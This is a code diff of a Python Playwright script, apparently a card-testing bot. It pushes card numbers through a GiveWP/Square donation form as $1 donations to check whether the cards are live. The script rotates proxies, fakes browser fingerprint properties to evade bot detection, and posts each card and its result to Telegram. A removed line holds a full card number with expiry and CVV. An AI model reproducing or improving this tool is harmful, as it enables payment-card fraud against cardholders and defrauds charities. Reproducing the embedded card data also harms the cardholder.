@@ -1,6 +1,6 @@
 #!/usr/bin/env python3
 # ============================================================
-#  sq_fast.py — v3.3 — fill react tracker + continue fix
+#  sq_fast.py — v4 — original working flow + speed tweaks ONLY
 # ============================================================
 
 import re, time, json, sys, asyncio
@@ -91,6 +91,10 @@ def mark_proxy_bad(s):
         log(f"marked bad: {s.split(':')[0]}:{s.split(':')[1]} (total bad: {len(_bad_proxies)})")
 
 
+class ProxyFail(Exception):
+    pass
+
+
 async def _wait_frame(page, url_part, timeout_s, poll_ms=150):
     deadline = time.time() + timeout_s
     while time.time() < deadline:
@@ -113,78 +117,9 @@ async def _wait_child_frame(frame, name_part, timeout_s, poll_ms=150):
     return None
 
 
-async def _fill_fast(frame, selector, value):
-    """Set value + reset React _valueTracker so framework detects change."""
-    try:
-        return await frame.evaluate("""([sel, val]) => {
-            const el = document.querySelector(sel);
-            if (!el) return false;
-            try {
-                const desc = Object.getOwnPropertyDescriptor(
-                    window.HTMLInputElement.prototype, 'value');
-                if (desc && desc.set) desc.set.call(el, val);
-                else el.value = val;
-                // React 16+ uses _valueTracker — must reset it to force onChange
-                if (el._valueTracker && el._valueTracker.setValue) {
-                    el._valueTracker.setValue('');
-                } else if (el._valueTracker && el._valueTracker.set) {
-                    el._valueTracker.set('');
-                }
-            } catch(e) { el.value = val; }
-            el.dispatchEvent(new Event('input', {bubbles: true}));
-            el.dispatchEvent(new Event('change', {bubbles: true}));
-            el.dispatchEvent(new Event('blur', {bubbles: true}));
-            return true;
-        }""", [selector, value])
-    except Exception:
-        return False
-
-
-async def _click_with_wait(frame, selectors, timeout_s=8.0, poll_s=0.25):
-    deadline = time.time() + timeout_s
-    while time.time() < deadline:
-        for sel in selectors:
-            try:
-                loc = frame.locator(sel).first
-                if await loc.count() > 0:
-                    try:
-                        await loc.click(timeout=2000, force=True)
-                        return True
-                    except Exception:
-                        pass
-            except Exception:
-                continue
-        await asyncio.sleep(poll_s)
-    return False
-
-
-STEP2_COND = """() => {
-    const steps = document.querySelectorAll('.givewp-donation-form__step');
-    for (const s of steps) {
-        if (s.className.includes('--visible') && !s.className.includes('--start')) {
-            if (s.querySelector('input[name="firstName"]')) return true;
-        }
-    }
-    return false;
-}"""
-
-STEP3_COND = """() => {
-    const steps = document.querySelectorAll('.givewp-donation-form__step');
-    for (const s of steps) {
-        if (s.className.includes('--visible')) {
-            if (s.querySelector('input[name="address1"]')) return true;
-        }
-    }
-    return false;
-}"""
-
-
-class ProxyFail(Exception):
-    pass
-
-
 async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
                             proxy_dict=None, tg_updates=True):
+    """Original GiveWPSquareChecker flow — speed tweaks only."""
     t_start = time.time()
     timings = {}
     result = {"ok": False, "status": "ERROR", "message": "",
@@ -203,13 +138,13 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
     city, state, zip_code = "Schneider", "CA", "90011"
     amount = "1"
 
-    async def _t(label, t0, extra=""):
+    def _t(label, t0, extra=""):
         dt = round(time.time() - t0, 2)
         timings[label] = dt
         line = f"⏱ {label}: {dt}s {extra}".strip()
         log(line)
         if tg_updates and dt > 2:
-            await tg(line)
+            asyncio.create_task(tg(line))
 
     if tg_updates:
         await tg(f"🚀 square check\ncard: {card_full}\nproxy: {proxy_dict['server'] if proxy_dict else 'direct'}")
@@ -236,6 +171,8 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
                 Object.defineProperty(navigator, 'webdriver', {get: () => undefined});
                 Object.defineProperty(navigator, 'plugins', {get: () => [1,2,3,4,5]});
                 Object.defineProperty(navigator, 'languages', {get: () => ['en-US','en']});
+                Object.defineProperty(navigator, 'hardwareConcurrency', {get: () => 8});
+                Object.defineProperty(navigator, 'deviceMemory', {get: () => 8});
             """)
             page = await ctx.new_page()
 
@@ -273,7 +210,7 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
             page.on("response", on_response)
             await ctx.route("**/*givewp-route=donate*", intercept_donate)
 
-            # goto
+            # ── goto ── (was: goto + wait 5s + reload + wait 5s)
             t0 = time.time()
             try:
                 await page.goto(target_url, wait_until="domcontentloaded", timeout=45_000)
@@ -283,26 +220,25 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
                                          "connection", "econnrefused", "err_tunnel")):
                     raise ProxyFail(f"goto: {str(e)[:100]}")
                 raise
-            await _t("goto", t0)
+            _t("goto", t0)
 
-            # iframe
+            # ── iframe ── (was: 5s+5s wait + 30×500ms polling = 25s)
             t0 = time.time()
             give_frame = await _wait_frame(page, "givewp-route=donation-form-view", 10)
             if not give_frame:
                 log("iframe not found — reloading once")
-                if tg_updates:
-                    await tg("↻ reload (iframe not found)")
                 try:
                     await page.reload(wait_until="domcontentloaded", timeout=45_000)
                 except Exception as e:
                     raise ProxyFail(f"reload: {str(e)[:100]}")
                 give_frame = await _wait_frame(page, "givewp-route=donation-form-view", 12)
-            await _t("iframe", t0, extra=f"(found={bool(give_frame)})")
+            _t("iframe", t0, extra=f"(found={bool(give_frame)})")
             if not give_frame:
                 raise ProxyFail("iframe not found after reload")
 
-            # one_time
+            # ── One Time ── (was: 7 selectors × click(5000) + JS fallback + wait 1.5s)
             t0 = time.time()
+            one_time_clicked = False
             for sel in ['button:has-text("One Time")', 'label:has-text("One Time")',
                         'div[role="radio"]:has-text("One Time")', 'span:has-text("One Time")',
                         'li:has-text("One Time")', '[data-value="one-time"]',
@@ -311,105 +247,136 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
                     loc = give_frame.locator(sel).first
                     if await loc.count() > 0:
                         await loc.click(timeout=2000, force=True)
+                        one_time_clicked = True
                         break
                 except Exception: continue
-            await _t("one_time", t0)
+            if not one_time_clicked:
+                try:
+                    await give_frame.evaluate("""() => {
+                        for (const el of document.querySelectorAll('*')) {
+                            if ((el.innerText || '').trim() === 'One Time' && el.children.length === 0) {
+                                el.click(); return true;
+                            }
+                        }
+                        return false;
+                    }""")
+                except Exception: pass
+            _t("one_time", t0)
 
-            # amount
+            # ── amount ── (was: click + fill + type(delay=50) + wait 1.5s)
             t0 = time.time()
             for sel in ['input#amount-custom', 'input[placeholder*="amount" i]']:
-                if await _fill_fast(give_frame, sel, amount):
-                    break
-            await _t("amount", t0)
+                try:
+                    loc = give_frame.locator(sel).first
+                    if await loc.count() > 0:
+                        await loc.scroll_into_view_if_needed()
+                        await loc.click()
+                        await loc.fill("")
+                        await loc.type(amount, delay=20)
+                        break
+                except Exception: continue
+            _t("amount", t0)
 
-            # donate click
+            # ── Donate now ── (was: click(timeout=10000) + wait 15-18s polling for step2)
             t0 = time.time()
-            donate_clicked = await _click_with_wait(
-                give_frame,
-                ['button[type="submit"]:has-text("Donate now")',
-                 'button:has-text("Donate now")',
-                 'button[type="submit"]'],
-                timeout_s=8.0,
-            )
-            await _t("donate_click", t0, extra=f"(ok={donate_clicked})")
-            if not donate_clicked:
+            donate_ok = False
+            for sel in ['button[type="submit"]:has-text("Donate now")',
+                        'button:has-text("Donate now")',
+                        'button[type="submit"]']:
+                try:
+                    btn = give_frame.locator(sel).first
+                    if await btn.count() > 0:
+                        await btn.click(timeout=3000, force=True)
+                        donate_ok = True
+                        break
+                except Exception: continue
+            _t("donate_click", t0, extra=f"(ok={donate_ok})")
+            if not donate_ok:
                 result["message"] = "donate click failed"
                 result["elapsed"] = round(time.time() - t_start, 2)
                 return result
 
-            # step2
+            # ── step2 wait ── (was: 18×1000ms polling = 18s)
             t0 = time.time()
             step2_ok = False
             try:
-                await give_frame.wait_for_function(STEP2_COND, timeout=15_000, polling=150)
+                await give_frame.wait_for_function("""() => {
+                    const steps = document.querySelectorAll('.givewp-donation-form__step');
+                    for (const s of steps) {
+                        if (s.className.includes('--visible') && !s.className.includes('--start')) {
+                            if (s.querySelector('input[name="firstName"]')) return true;
+                        }
+                    }
+                    return false;
+                }""", timeout=15_000, polling=150)
                 step2_ok = True
             except Exception: pass
-            await _t("step2_wait", t0, extra=f"(ok={step2_ok})")
+            _t("step2_wait", t0, extra=f"(ok={step2_ok})")
             if not step2_ok:
                 result["message"] = "step2 not reached"
                 result["elapsed"] = round(time.time() - t_start, 2)
                 return result
 
-            # name/email — fast fill with react tracker reset
+            # ── name/email ── (was: click + fill + type(delay=30) per field)
             t0 = time.time()
             for sel, val in [('input[name="firstName"]', first_name),
                              ('input[name="lastName"]', last_name),
                              ('input[name="email"]', email)]:
-                await _fill_fast(give_frame, sel, val)
-            await _t("name_fill", t0)
+                try:
+                    loc = give_frame.locator(sel).first
+                    if await loc.count() > 0:
+                        await loc.click()
+                        await loc.fill("")
+                        await loc.type(val, delay=15)
+                except Exception: pass
+            _t("name_fill", t0)
 
-            # continue click — only Continue selectors (no generic submit)
+            # ── Continue ── (was: click(timeout=10000) + 18s polling for step3)
             t0 = time.time()
-            cont_clicked = await _click_with_wait(
-                give_frame,
-                ['button[type="submit"]:has-text("Continue")',
-                 'button:has-text("Continue")'],
-                timeout_s=8.0,
-            )
-            await _t("continue_click", t0, extra=f"(ok={cont_clicked})")
-            if not cont_clicked:
+            cont_ok = False
+            for sel in ['button[type="submit"]:has-text("Continue")',
+                        'button:has-text("Continue")',
+                        'button[type="submit"]']:
+                try:
+                    btn = give_frame.locator(sel).first
+                    if await btn.count() > 0:
+                        await btn.click(timeout=3000, force=True)
+                        cont_ok = True
+                        break
+                except Exception: continue
+            _t("continue_click", t0, extra=f"(ok={cont_ok})")
+            if not cont_ok:
                 result["message"] = "continue click failed"
                 result["elapsed"] = round(time.time() - t_start, 2)
                 return result
 
-            # step3 — with retry on fail
+            # ── step3 wait ── (was: 18×1000ms polling = 18s)
             t0 = time.time()
             step3_ok = False
             try:
-                await give_frame.wait_for_function(STEP3_COND, timeout=15_000, polling=150)
+                await give_frame.wait_for_function("""() => {
+                    const steps = document.querySelectorAll('.givewp-donation-form__step');
+                    for (const s of steps) {
+                        if (s.className.includes('--visible')) {
+                            if (s.querySelector('input[name="address1"]')) return true;
+                        }
+                    }
+                    return false;
+                }""", timeout=15_000, polling=150)
                 step3_ok = True
-            except Exception:
-                # retry: re-fill + re-click continue
-                log("step3 not reached — retrying continue")
-                try:
-                    for sel, val in [('input[name="firstName"]', first_name),
-                                     ('input[name="lastName"]', last_name),
-                                     ('input[name="email"]', email)]:
-                        await _fill_fast(give_frame, sel, val)
-                    await _click_with_wait(
-                        give_frame,
-                        ['button[type="submit"]:has-text("Continue")',
-                         'button:has-text("Continue")'],
-                        timeout_s=4.0,
-                    )
-                    await give_frame.wait_for_function(STEP3_COND, timeout=10_000, polling=150)
-                    step3_ok = True
-                except Exception:
-                    pass
-            await _t("step3_wait", t0, extra=f"(ok={step3_ok})")
+            except Exception: pass
+            _t("step3_wait", t0, extra=f"(ok={step3_ok})")
             if not step3_ok:
                 result["message"] = "step3 not reached"
                 result["elapsed"] = round(time.time() - t_start, 2)
                 return result
 
-            # address
+            # ── address ── (was: select country + wait 2s + 4 fields × (click+fill+type) + state + check square + wait 3s)
             t0 = time.time()
             try:
-                await give_frame.evaluate("""() => {
-                    const s = document.querySelector('select[name="country"]');
-                    if (s) { s.value = 'US'; s.dispatchEvent(new Event('change', {bubbles: true})); }
-                }""")
+                await give_frame.select_option('select[name="country"]', "US", timeout=3000)
             except Exception: pass
+            # wait for state options to populate
             try:
                 await give_frame.wait_for_function("""() => {
                     const s = document.querySelector('select[name="state"]');
@@ -420,58 +387,73 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
                              ('input[name="address2"]', address2),
                              ('input[name="city"]', city),
                              ('input[name="zip"]', zip_code)]:
-                await _fill_fast(give_frame, sel, val)
+                try:
+                    loc = give_frame.locator(sel).first
+                    if await loc.count() > 0:
+                        await loc.click()
+                        await loc.fill("")
+                        await loc.type(val, delay=15)
+                except Exception: pass
+            for sel in ['select[name="state"]', 'select[autocomplete="address-level1"]']:
+                try:
+                    s = give_frame.locator(sel).first
+                    if await s.count() > 0:
+                        await s.select_option(state, timeout=3000)
+                        break
+                except Exception: continue
             try:
-                await give_frame.evaluate(f"""() => {{
-                    const s = document.querySelector('select[name="state"]');
-                    if (s) {{ s.value = '{state}'; s.dispatchEvent(new Event('change', {{bubbles: true}})); }}
-                }}""")
+                await give_frame.check('input#square', timeout=3000)
             except Exception: pass
-            try:
-                await give_frame.evaluate("""() => {
-                    const cb = document.querySelector('input#square');
-                    if (cb) { cb.click(); }
-                }""")
-            except Exception: pass
-            await _t("address_fill", t0)
+            _t("address_fill", t0)
 
-            # card iframe
+            # ── card iframe ── (was: 40×500ms polling = 20s)
             t0 = time.time()
             card_frame = await _wait_child_frame(give_frame, "single-card", 10, poll_ms=150)
-            await _t("card_iframe", t0, extra=f"(found={bool(card_frame)})")
+            _t("card_iframe", t0, extra=f"(found={bool(card_frame)})")
             if not card_frame:
                 result["message"] = "card iframe not found"
                 result["elapsed"] = round(time.time() - t_start, 2)
                 return result
 
-            # card fill
+            # ── card fields ── (SAME AS ORIGINAL — locator.click + keyboard.type)
             t0 = time.time()
 
-            async def _focus_and_type(selector, value, delay=30):
+            async def type_card(selectors, value, delay=60):
+                for sel in selectors:
+                    try:
+                        loc = card_frame.locator(sel).first
+                        if await loc.count() > 0:
+                            await loc.click()
+                            await card_frame.wait_for_timeout(100)
+                            await page.keyboard.press("Control+A")
+                            await page.keyboard.press("Delete")
+                            await page.keyboard.type(value, delay=delay)
+                            await page.keyboard.press("Tab")
+                            return True
+                    except Exception: continue
+                return False
+
+            ok1 = await type_card(['#cardNumber', 'input[name="cardNumber"]'], cn)
+            ok2 = await type_card(['#expirationDate', 'input[name="expirationDate"]'], exp_str)
+            ok3 = await type_card(['#cvv', 'input[name="cvv"]'], cv)
+            log(f"card fill: number={ok1} exp={ok2} cvv={ok3}")
+
+            # ── postal code ──
+            for sel in ['#postalCode', 'input[name="postalCode"]', 'input[name="postal_code"]',
+                        'input[autocomplete="postal-code"]', 'input[placeholder*="postal" i]',
+                        'input[placeholder*="zip" i]', 'input[id*="postal" i]', 'input[id*="zip" i]']:
                 try:
-                    focused = await card_frame.evaluate("""(sel) => {
-                        const el = document.querySelector(sel);
-                        if (!el) return false;
-                        el.focus(); el.click();
-                        return true;
-                    }""", selector)
-                    if not focused:
-                        return False
-                    await page.keyboard.press("Control+A")
-                    await page.keyboard.press("Delete")
-                    await page.keyboard.type(value, delay=delay)
-                    await page.keyboard.press("Tab")
-                    return True
-                except Exception:
-                    return False
+                    loc = card_frame.locator(sel).first
+                    if await loc.count() > 0 and await loc.is_visible():
+                        await loc.click()
+                        await card_frame.wait_for_timeout(100)
+                        await page.keyboard.type(zip_code, delay=60)
+                        await page.keyboard.press("Tab")
+                        break
+                except Exception: continue
+            _t("card_type", t0)
 
-            await _focus_and_type('#cardNumber', cn)
-            await _focus_and_type('#expirationDate', exp_str)
-            await _focus_and_type('#cvv', cv)
-            await _focus_and_type('#postalCode', zip_code)
-            await _t("card_type", t0)
-
-            # nonce wait — 12s timeout (shorter)
+            # ── nonce wait ── (was: 20×1000ms polling = 20s)
             t0 = time.time()
             nonce_ok = False
             try:
@@ -480,7 +462,7 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
                         if (inp.name && inp.name.includes('square-card-nonce') && inp.value) return true;
                     }
                     return false;
-                }""", timeout=12_000, polling=150)
+                }""", timeout=15_000, polling=150)
                 nonce_ok = True
                 val = await give_frame.evaluate("""() => {
                     for (const inp of document.querySelectorAll('input')) {
@@ -490,41 +472,41 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
                 }""")
                 if val: captured["nonce"] = val
             except Exception: pass
-            await _t("nonce_wait", t0, extra=f"(ok={nonce_ok})")
-
+            _t("nonce_wait", t0, extra=f"(ok={nonce_ok})")
             if not nonce_ok:
-                result["message"] = "nonce not generated (card validation failed)"
+                result["message"] = "nonce not generated"
                 result["elapsed"] = round(time.time() - t_start, 2)
-                if tg_updates:
-                    await tg(f"❌ nonce fail — bailing ({result['elapsed']}s)")
                 return result
 
-            # submit
+            # ── submit ──
             t0 = time.time()
-            submitted = await _click_with_wait(
-                give_frame,
-                ['button[type="submit"]:has-text("Donate now")',
-                 'button:has-text("Donate now")',
-                 'button[type="submit"]'],
-                timeout_s=8.0,
-            )
-            await _t("submit", t0, extra=f"(ok={submitted})")
+            submitted = False
+            for sel in ['button[type="submit"]:has-text("Donate now")',
+                        'button[type="submit"]', 'button:has-text("Donate now")']:
+                try:
+                    btn = give_frame.locator(sel).first
+                    if await btn.count() > 0:
+                        await btn.click(timeout=3000, force=True)
+                        submitted = True
+                        break
+                except Exception: continue
+            _t("submit", t0, extra=f"(ok={submitted})")
             if not submitted:
                 result["message"] = "submit failed"
                 result["elapsed"] = round(time.time() - t_start, 2)
                 return result
 
-            # response
+            # ── response wait ── (was: 60×1000ms polling = 60s)
             t0 = time.time()
             deadline = time.time() + 60
             while time.time() < deadline:
                 if response_data["checkout_response"]:
                     break
-                await asyncio.sleep(0.2)
-            await _t("response_wait", t0,
-                     extra=f"(got={'yes' if response_data['checkout_response'] else 'no'})")
+                await asyncio.sleep(0.3)
+            _t("response_wait", t0,
+               extra=f"(got={'yes' if response_data['checkout_response'] else 'no'})")
 
-            # parse
+            # ── parse ── (SAME AS ORIGINAL)
             if response_data["checkout_response"]:
                 try:
                     j = json.loads(response_data["checkout_response"])
@@ -604,7 +586,7 @@ async def check_with_rotation(card_full, tg_updates=True):
 
 
 async def main():
-    card = sys.argv[1] if len(sys.argv) > 1 else "5144010841785079|07|2029|345"
+    card = sys.argv[1] if len(sys.argv) > 1 else "4111111111111111|12|2027|123"
     res = await check_with_rotation(card, tg_updates=True)
     print(f"\n[RESULT] {res['status']} | {res['message']} | {res['elapsed']}s", flush=True)
     print("[TIMINGS]:", flush=True)
